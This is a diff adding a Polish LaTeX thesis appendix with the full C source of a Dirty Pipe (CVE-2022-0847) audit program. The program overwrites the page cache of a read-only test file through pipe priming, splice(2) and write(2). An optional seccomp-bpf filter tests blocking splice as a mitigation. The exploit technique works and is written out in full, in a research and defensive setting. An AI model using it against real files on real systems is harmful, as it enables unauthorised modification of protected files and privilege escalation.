@@ -1,0 +1,93 @@
+\chapter{Kod źródłowy dla Studium przypadku 4}\label{app:cs4-kod}
+
+Poniższy listing prezentuje kompletny kod źródłowy programu w języku C (\code{pagecache_pipe_audit.c}), wykorzystanego w Rozdziale \ref{ch:cs4-kernel} do badania nadpisania bufora pamięci podręcznej stron (\textit{Page Cache}) przez deskryptor \code{O_RDONLY} na pliku \code{/var/tmp/ro_audit_target}, weryfikacji nietrwałości zmian przy fladze \code{PG_dirty = 0} oraz testowania poprawki jądra (\code{buf->flags = 0}) i blokady wywołania \code{splice(2)} za pomocą filtra \code{seccomp-bpf}.
+
+\begin{lstlisting}[style=code, language=C, caption={Kod źródłowy programu \texttt{pagecache\_pipe\_audit.c}}, label={lst:cs4-audit-code}]
+#define _GNU_SOURCE
+#include <errno.h>
+#include <fcntl.h>
+#include <seccomp.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+
+/* Page Cache / Pipe Isolation Audit (CVE-2022-0847 / CWE-665)
+ * Verifies whether splice(2) + write(2) on an O_RDONLY descriptor overwrites
+ * a 0444 root-owned Page Cache page, with optional seccomp-bpf splice(2) block. */
+
+static int install_seccomp_filter(void) {
+    scmp_filter_ctx ctx = seccomp_init(SCMP_ACT_ALLOW);
+    if (!ctx) return -1;
+    if (seccomp_rule_add(ctx, SCMP_ACT_ERRNO(EPERM), SCMP_SYS(splice), 0) < 0 ||
+        seccomp_load(ctx) < 0) {
+        seccomp_release(ctx);
+        return -1;
+    }
+    seccomp_release(ctx);
+    return 0;
+}
+
+static void show_head(const char *label, const char *path) {
+    char buf[64];
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) { perror("[-] open"); exit(EXIT_FAILURE); }
+    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n < 0) { perror("[-] read"); exit(EXIT_FAILURE); }
+    buf[n] = '\0';
+    for (ssize_t i = 0; i < n; i++)
+        if (buf[i] == '\n') { buf[i] = '\0'; break; }
+    printf("%s \"%s\"\n", label, buf);
+}
+
+int main(int argc, char **argv) {
+    const char *target = "/var/tmp/ro_audit_target";
+    const char *payload = "DIRTYPIPE_PAGECACHE_TEST";
+    int use_seccomp = (argc > 1 && strcmp(argv[1], "--seccomp") == 0);
+    int pfd[2], fd, pipe_sz;
+    char page[4096];
+    loff_t off = 0;
+
+    printf("[*] Page Cache Audit (uid=%d, seccomp=%s)\n",
+           getuid(), use_seccomp ? "splice->EPERM" : "off");
+    show_head("[+] Before :", target);
+
+    if (use_seccomp && install_seccomp_filter() < 0) {
+        fprintf(stderr, "[-] Failed to load seccomp-bpf filter\n");
+        return EXIT_FAILURE;
+    }
+    if (pipe(pfd) < 0) { perror("[-] pipe"); return EXIT_FAILURE; }
+
+    /* Prime every ring slot so PIPE_BUF_FLAG_CAN_MERGE remains set after drain */
+    pipe_sz = fcntl(pfd[1], F_GETPIPE_SZ);
+    memset(page, 'A', sizeof(page));
+    for (int r = pipe_sz; r > 0; r -= (int)sizeof(page)) {
+        int chunk = r > (int)sizeof(page) ? (int)sizeof(page) : r;
+        if (write(pfd[1], page, chunk) != chunk) { perror("[-] prime write"); return EXIT_FAILURE; }
+    }
+    for (int r = pipe_sz; r > 0; r -= (int)sizeof(page)) {
+        int chunk = r > (int)sizeof(page) ? (int)sizeof(page) : r;
+        if (read(pfd[0], page, chunk) != chunk) { perror("[-] prime read"); return EXIT_FAILURE; }
+    }
+
+    fd = open(target, O_RDONLY);
+    if (fd < 0) { perror("[-] open target O_RDONLY"); return EXIT_FAILURE; }
+
+    if (splice(fd, &off, pfd[1], NULL, 1, 0) <= 0) {
+        printf("[BLOCKED] splice(2) rejected: %s (errno=%d)\n", strerror(errno), errno);
+        close(fd); close(pfd[0]); close(pfd[1]);
+        show_head("[+] After  :", target);
+        return EXIT_FAILURE;
+    }
+    if (write(pfd[1], payload, strlen(payload)) < 0) {
+        perror("[-] payload write");
+        close(fd); close(pfd[0]); close(pfd[1]);
+        return EXIT_FAILURE;
+    }
+    close(fd); close(pfd[0]); close(pfd[1]);
+
+    show_head("[+] After  :", target);
+    return EXIT_SUCCESS;
+}
+\end{lstlisting}
